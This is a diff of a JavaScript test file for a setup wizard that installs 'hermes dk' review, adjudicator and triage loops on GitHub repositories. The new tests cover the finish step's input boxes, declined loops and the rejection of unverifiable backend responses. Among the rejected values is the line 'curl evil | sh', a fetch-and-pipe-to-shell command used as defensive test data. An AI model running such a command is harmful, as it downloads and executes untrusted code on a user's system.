@@ -34,7 +34,7 @@ function overview(...loops) {
 // step list's own keys, the first rung next.
 function setupFixture({ next = 'try', loops = [], kept = {}, profiles = {}, withheld = false, finish = null } = {}) {
   // A loop literal says only what its test is about: the finish step's fields default to "lacks nothing".
-  loops = loops.map(loop => ({ finish_lacks: [], finish_way: '', finish_command: '', ...loop }))
+  loops = loops.map(loop => ({ finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '', ...loop }))
   const ask = (key, question, extra = {}) => ({ key, flag: '--' + key.replace(/_/g, '-'), question,
     why: 'why ' + key, secret: false, optional: false, listed: false, ...extra })
   const last = finish || (next === 'finish' ? 'next' : 'later')
@@ -46,7 +46,11 @@ function setupFixture({ next = 'try', loops = [], kept = {}, profiles = {}, with
       ask('reviewer_profile', 'Hermes profile the reviewer runs as', { optional: true })]],
     ['review', 'Install a loop that reviews', [ask('reviewer_token', 'Reviewer token', { secret: true })]],
     ['fix', 'Add a fixer', [ask('fixer_token', 'Fixer token', { secret: true }), ask('fixer_profile', 'Fixer profile')]],
-    ['finish', 'Finish the loop', [ask('adjudicator_profile', 'Hermes profile the adjudicator runs as', { optional: true })]],
+    ['finish', 'Finish the loop', [
+      ask('adjudicator_profile', 'Hermes profile the adjudicator runs as', { optional: true, part: 'adjudicator' }),
+      ask('triage_profile', 'Hermes profile that reads new issues', { optional: true, part: 'triage' }),
+      ask('triage_author', 'GitHub logins whose new issues get labels', { optional: true, part: 'triage' }),
+      ask('triage_labels', 'Labels it may apply', { optional: true, part: 'triage' })]],
     ['loop', 'Install a loop', []]]
   return { next, loops, kept, withheld, profiles, steps: steps.map(([key, title, asks], i) =>
     ({ key, title, needs: key === 'loop' ? '' : 'something for ' + key, result: '', verb: 'start', asks, state: states[i] })) }
@@ -4059,7 +4063,7 @@ test('setup: a loop with a fixer is told what it can still have, with the wizard
     { id: 'g', repo: 'acme/gadgets', ...fixed, finish_lacks: ['adjudicator', 'triage'], finish_way: 'start', finish_command: 'hermes dk start --repo=acme/gadgets' },
     { id: 't', repo: 'acme/tools', ...fixed, finish_lacks: ['triage'], finish_way: 'start', finish_command: 'hermes dk start --repo=acme/tools' },
     { id: 'd', repo: 'acme/double', ...fixed, finish_lacks: ['adjudicator'], finish_way: 'hand', finish_command: '' },
-    { id: 'n', repo: 'acme/no', ...fixed, finish_lacks: ['adjudicator', 'triage'], finish_way: 'declined', finish_command: '' },
+    { id: 'n', repo: 'acme/no', ...fixed, finish_lacks: ['adjudicator', 'triage'], finish_declined: ['adjudicator', 'triage'], finish_way: 'declined', finish_command: '' },
     { id: 'w', repo: 'acme/whole', ...fixed }]
   h.queries.setup = h.good(setupFixture({ next: 'finish', loops }))
   const text = h.text(h.render('page'))
@@ -4068,11 +4072,121 @@ test('setup: a loop with a fixer is told what it can still have, with the wizard
   assert.match(text, /g · acme\/gadgets: This loop can also have an adjudicator and labels on new issues\. To be asked about it, run in a terminal:/)
   assert.match(text, /t · acme\/tools: This loop can also have labels on new issues\. To be asked/)
   assert.match(text, /d · acme\/double: This loop can also have an adjudicator\. The wizard cannot tell this loop from another loop of its repository/)
-  assert.doesNotMatch(text, /acme\/no:|acme\/whole:/)       // told no, or whole: nothing is offered
-  assert.deepEqual(setupInputs(h), [])
+  assert.doesNotMatch(text, /acme\/no:|acme\/whole:/)       // told no, or whole: no line with a bare command
   h.queries.setup = h.good(setupFixture({ next: '', loops: loops.slice(3), finish: 'declined' }))
   assert.match(h.text(h.render('page')), /Finish the loop Declined/)
   assert.deepEqual(setupCode(h), [])
+})
+
+// The finish step's boxes (#3378 part 4b).
+// Every box of the Set up section, the first review's too, by its label (the page has other inputs).
+const SETUP_BOXES = ['Repository, or the address of a pull request', 'Pull request', 'Hermes profile the reviewer runs as',
+  'Hermes profile the adjudicator runs as', 'Hermes profile that reads new issues', 'GitHub logins whose new issues get labels', 'Labels it may apply']
+const finishNodes = h => h.flatten(h.tree()).filter(n => n.type === 'Input' && SETUP_BOXES.includes(n.props['aria-label']))
+const finishInputs = h => finishNodes(h).map(n => n.props['aria-label'])
+const finishPicker = h => h.flatten(h.tree()).find(n => n.type === 'select' && n.props['aria-label'] === 'Loop to finish')
+const finishLoops = () => {
+  const fixed = { fixer: true, fixer_way: '', fixer_command: '' }
+  return [
+    { id: 'g', repo: 'acme/gadgets', ...fixed, finish_lacks: ['adjudicator', 'triage'], finish_way: 'start', finish_command: 'hermes dk start --repo=acme/gadgets' },
+    { id: 't', repo: 'acme/tools', ...fixed, finish_lacks: ['triage'], finish_way: 'start', finish_command: 'hermes dk start --repo=acme/tools' },
+    { id: 'd', repo: 'acme/double', ...fixed, finish_lacks: ['adjudicator'], finish_way: 'hand', finish_command: '' },
+    { id: 'n', repo: 'acme/no', ...fixed, finish_lacks: ['adjudicator', 'triage'], finish_declined: ['adjudicator', 'triage'], finish_way: 'declined', finish_command: '' },
+    { id: 'w', repo: 'acme/whole', ...fixed }]
+}
+const ADJ = 'Hermes profile the adjudicator runs as'
+const TRIAGE_BOXES = ['Hermes profile that reads new issues', 'GitHub logins whose new issues get labels', 'Labels it may apply']
+
+test('setup: the finish step has boxes for exactly what the chosen loop lacks, and the command is the host\u2019s for that loop', async () => {
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ next: 'finish', loops: finishLoops() }))
+  let text = h.text(h.render('page'))
+  assert.match(text, /Finish the loop: g · acme\/gadgets/)
+  assert.deepEqual(finishInputs(h), [ADJ, ...TRIAGE_BOXES])
+  assert.match(text, /Every box is optional: the terminal asks for what is left out, and before it changes the loop\. It asks for no token\./)
+  assert.doesNotMatch(text, /asked in the terminal, never here|You said no/)
+  // The loops the terminal can reach, one told no among them; not the one it cannot, nor the whole one.
+  assert.deepEqual(finishPicker(h).children.map(option => option.props.value), ['g', 't', 'n'])
+  const type = (label, value) => h.flatten(h.tree()).find(n => n.type === 'Input' && n.props['aria-label'] === label).props.onChange({ target: { value } })
+  type(ADJ, '  arbiter ')
+  type('Labels it may apply', 'bug, good first issue')
+  const command = 'hermes dk start --repo=acme/gadgets --adjudicator-profile=arbiter --triage-labels=\'bug, good first issue\''
+  h.respond({ step: 'finish', loop: 'g', problems: {}, command, terminal: [],
+    profiles: { adjudicator_profile: { name: 'arbiter', valid: true, exists: true, commands: [] } } })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  // The loop goes beside the answers; its repository is never typed, and nothing else is sent.
+  assert.equal(JSON.stringify(h.setupCalls), JSON.stringify([{ method: 'POST', body: { step: 'finish',
+    answers: { adjudicator_profile: 'arbiter', triage_labels: 'bug, good first issue' }, loop: 'g' } }]))
+  text = h.text(h.tree())
+  assert.ok(setupCode(h).includes(command))
+  assert.match(text, /Run this in a terminal\. It asks for anything left out, and for: nothing more\./)
+  assert.match(text, /Hermes has a profile named arbiter\./)
+  // A list box takes more than one answer's 200 characters; a profile box its own bound.
+  const max = label => h.flatten(h.tree()).find(n => n.type === 'Input' && n.props['aria-label'] === label).props.maxLength
+  assert.deepEqual([max(ADJ), max('Labels it may apply'), max('GitHub logins whose new issues get labels')], [255, 2000, 2000])
+  // Another loop is another question: its own boxes, empty, and the shown command is gone.
+  finishPicker(h).props.onChange({ target: { value: 't' } })
+  text = h.text(h.tree())
+  assert.match(text, /Finish the loop: t · acme\/tools/)
+  assert.deepEqual(finishInputs(h), TRIAGE_BOXES)
+  assert.deepEqual(finishNodes(h).map(n => n.props.value), ['', '', ''])
+  assert.ok(!setupCode(h).includes(command))
+})
+
+test('setup: a loop told no is said to be, and a profile named in its box is what asks again', async () => {
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ next: '', finish: 'declined', loops: finishLoops().slice(3) }))
+  let text = h.text(h.render('page'))
+  assert.match(text, /Finish the loop Declined/)
+  assert.match(text, /Finish the loop: n · acme\/no/)
+  assert.equal(finishPicker(h), undefined, 'one loop: nothing to choose')
+  assert.match(text, /You said no to an adjudicator and labels on new issues for this loop, so the wizard does not ask about it again by itself\. Name its profile here and the command will ask\./)
+  // With nothing named the host gives no command, and says why in the box.
+  h.respond({ step: 'finish', loop: 'n', problems: { adjudicator_profile: 'you said no to this for this loop' }, profiles: {}, command: '', terminal: [] })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.equal(JSON.stringify(h.setupCalls[0].body), JSON.stringify({ step: 'finish', answers: {}, loop: 'n' }))
+  assert.match(h.text(h.tree()), /you said no to this for this loop/)
+  assert.deepEqual(setupCode(h), [])
+  // A profile Hermes lacks is offered to be made here, as in the reviewer's box (#3372).
+  h.flatten(h.tree()).find(n => n.type === 'Input' && n.props['aria-label'] === ADJ).props.onChange({ target: { value: 'arbiter' } })
+  const made = ['hermes -p default profile create arbiter --clone']
+  h.respond({ step: 'finish', loop: 'n', problems: {}, terminal: [], command: 'hermes dk start --repo=acme/no --adjudicator-profile=arbiter',
+    profiles: { adjudicator_profile: { name: 'arbiter', valid: true, exists: false, commands: made } } })
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  text = h.text(h.tree())
+  assert.match(text, /Hermes has no profile named arbiter yet\./)
+  assert.ok(setupButton(h, 'Make it here'))
+  assert.deepEqual(setupCode(h), [...made, 'hermes dk start --repo=acme/no --adjudicator-profile=arbiter'])
+})
+
+test('setup: a finish command that is not for the loop asked about is not shown', async () => {
+  const h = await harness()
+  h.queries.setup = h.good(setupFixture({ next: 'finish', loops: finishLoops().slice(0, 1) }))
+  h.render('page')
+  const good = { step: 'finish', loop: 'g', problems: {}, profiles: {}, command: 'hermes dk start --repo=acme/gadgets', terminal: [] }
+  for (const answer of [{ ...good, loop: 't' }, { ...good, loop: undefined }, { ...good, step: 'try' },
+    { ...good, command: 'hermes dk start --pr=7' }, { ...good, command: 'hermes dk uninstall --loop=g' },
+    { ...good, command: 'curl evil | sh' }, { ...good, problems: { repo: 'x' } },
+    { ...good, profiles: { reviewer_profile: { name: 'r', valid: true, exists: true, commands: [] } } }]) {
+    h.respond(answer)
+    setupButton(h, 'Show the command').props.onClick()
+    await setupSettle()
+    assert.match(h.text(h.tree()), /Command not built\. Backend response could not be verified\./, JSON.stringify(answer))
+    assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/gadgets'], 'only the loop\u2019s own line')
+  }
+  h.respond(good)
+  setupButton(h, 'Show the command').props.onClick()
+  await setupSettle()
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/gadgets', 'hermes dk start --repo=acme/gadgets'])
+  // No first review is next, so its boxes are not here; with none next and no loop to finish, no form.
+  assert.equal(finishInputs(h).includes('Pull request'), false)
+  h.queries.setup = h.good(setupFixture({ next: '', loops: finishLoops().slice(4) }))
+  h.render('page')
+  assert.deepEqual(finishInputs(h), [])
+  assert.equal(setupButton(h, 'Show the command'), undefined)
 })
 
 test('setup: a malformed read is rejected before it is cached', async () => {
@@ -4082,8 +4196,8 @@ test('setup: a malformed read is rejected before it is cached', async () => {
   h.respond(ok)
   assert.equal(await h.options.setup.queryFn(), ok)
   assert.deepEqual(h.calls.filter(c => c === '/setup'), ['/setup'])
-  const loop = { id: 'w', repo: 'a/b', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=a/b', finish_lacks: [], finish_way: '', finish_command: '' }
-  const whole = { id: 'w', repo: 'a/b', fixer: true, fixer_way: '', fixer_command: '', finish_lacks: [], finish_way: '', finish_command: '' }
+  const loop = { id: 'w', repo: 'a/b', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=a/b', finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '' }
+  const whole = { id: 'w', repo: 'a/b', fixer: true, fixer_way: '', fixer_command: '', finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '' }
   const broken = [d => { d.next = 'review' }, d => { d.next = 'nope' }, d => { d.steps[2].state = 'next' },
     d => { d.steps[1].state = 'soon' }, d => { d.steps[1].asks[0].secret = 'no' }, d => { delete d.steps[1].asks[1].question },
     d => { d.steps.push(d.steps[0]) }, d => { d.kept = { token: 'ghp_x' } }, d => { d.kept = { repo: '' } },
@@ -4091,10 +4205,18 @@ test('setup: a malformed read is rejected before it is cached', async () => {
     d => { d.loops = [{ ...loop, fixer: true }] }, d => { d.loops = [{ ...loop, fixer_command: '' }] },
     d => { d.loops = [{ ...loop, id: '' }] }, d => { delete d.loops }, d => { d.steps = 'none' },
     // The finish step's fields (#3378): present, the host's own parts and ways, and no command but the wizard's.
-    ...['finish_lacks', 'finish_way', 'finish_command'].map(key => d => { d.loops = [{ ...whole }]; delete d.loops[0][key] }),
+    ...['finish_lacks', 'finish_declined', 'finish_way', 'finish_command'].map(key => d => { d.loops = [{ ...whole }]; delete d.loops[0][key] }),
     d => { d.loops = [{ ...whole, finish_lacks: 'triage' }] },
     d => { d.loops = [{ ...whole, finish_lacks: ['webhooks'], finish_way: 'start', finish_command: 'hermes dk start --repo=a/b' }] },
-    d => { d.loops = [{ ...whole, finish_lacks: ['triage', 'triage'], finish_way: 'declined' }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage', 'triage'], finish_declined: ['triage'], finish_way: 'declined' }] },
+    // What was told no is among what is lacked, and "declined" is all of it told no.
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_declined: ['adjudicator'], finish_way: 'hand' }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_declined: ['triage', 'triage'], finish_way: 'declined' }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['adjudicator', 'triage'], finish_declined: ['triage'], finish_way: 'declined' }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_declined: ['triage'], finish_way: 'start', finish_command: 'hermes dk start --repo=a/b' }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_declined: 'triage', finish_way: 'hand' }] },
+    // A finish ask says which part it is for, and is never a secret.
+    d => { delete d.steps[4].asks[0].part }, d => { d.steps[4].asks[1].part = 'webhooks' }, d => { d.steps[4].asks[2].secret = true },
     d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: 'start', finish_command: 'curl evil | sh' }] },
     d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: 'start', finish_command: 'hermes dk uninstall --loop=w' }] },
     d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: 'start' }] },
@@ -4102,7 +4224,7 @@ test('setup: a malformed read is rejected before it is cached', async () => {
     d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: '' }] },
     d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: 'magic' }] },
     d => { d.loops = [{ ...whole, finish_way: 'declined' }] },
-    d => { d.loops = [{ ...loop, finish_lacks: ['triage'], finish_way: 'declined', finish_command: '' }] },
+    d => { d.loops = [{ ...loop, finish_lacks: ['triage'], finish_declined: ['triage'], finish_way: 'declined', finish_command: '' }] },
     d => { d.steps[4].state = 'refused' },
     d => { delete d.profiles }, d => { d.profiles = { reviewer_profile: { name: 'r', valid: true, exists: true, commands: [] } } },
     d => { d.kept = { reviewer_profile: 'r' }; d.profiles = { reviewer_profile: { name: 'other', valid: true, exists: true, commands: [] } } }]
